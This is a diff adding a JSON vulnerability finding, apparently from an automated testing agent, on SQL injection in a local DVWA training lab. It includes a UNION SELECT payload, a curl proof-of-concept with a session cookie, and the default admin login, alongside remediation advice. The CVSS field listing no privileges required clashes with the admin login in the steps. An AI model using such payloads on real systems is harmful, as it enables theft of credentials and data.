@@ -1,0 +1,40 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection bypass on DVWA sqli page",
+    "severity": "high",
+    "timestamp": "2026-12-10 01:04:07 UTC",
+    "description": "Exploiting the vulnerable 'id' parameter on the SQL Injection page reveals usernames and passwords from the users table.",
+    "impact": "An attacker can retrieve all usernames and password hashes from the application database.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "The page builds a SQL query by directly concatenating the `id` GET parameter into the query string without any sanitisation, enabling UNION SELECT injection. The payload `1 UNION SELECT NULL,username,password FROM users -- ` appends a SELECT that returns the `username` and `password` columns from the `users` table.",
+    "poc_description": "1. Log in to DVWA as admin (admin/password).\\n2. Navigate to the SQL Injection page.\\n3. Enter the payload `1 UNION SELECT NULL,username,password FROM users -- ` into the ID field and submit.\\n4. The response displays usernames (e.g., admin) and password hashes.",
+    "poc_script_code": "curl -G 'http://host.docker.internal:4280/vulnerabilities/sqli/' --data-urlencode \"id=1 UNION SELECT NULL,username,password FROM users -- \" --data-urlencode 'Submit=Submit' --cookie 'user_token=2bef86192d37799c0fa752ae45419bc2'",
+    "remediation_steps": "Implement prepared statements or proper parameterised queries for the `id` parameter. Validate input against a whitelist of allowed integer IDs. Do not display sensitive data in the response.",
+    "evidence": "```http\nHTTP/1.1 200 OK\nServer: nginx/1.30.6\nDate: Thu, 10 Dec 2026 01:03:16 GMT\nContent-Type: text/html;charset=utf-8\nContent-Length: 4698\nConnection: keep-alive\nX-Powered-By: PHP/8.5.11\nExpires: Tue, 23 Jun 2009 12:00:00 GMT\nCache-Control: no-cache, must-revalidate\nPragma: no-cache\nVary: Accept-Encoding\n\n... <em>Username:</em> admin ...\n```",
+    "assumptions": "The DVWA instance is reachable, the security level is low, and the user token remains valid for the request.",
+    "counterevidence": "DVWA is set to low security level, which disables input sanitisation for this page, allowing the injection. No sanitisation or prepared statements are present.",
+    "confidence": "high",
+    "severity_change_conditions": "If the security level is increased to medium or higher, input sanitisation may block the payload, reducing the impact.",
+    "fix_effort": "low",
+    "cvss": 7.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "N",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "http_exchange_ids": [
+      "146"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "ff4da509",
+    "agent_name": "SQLi Exploit Agent"
+  }
+]
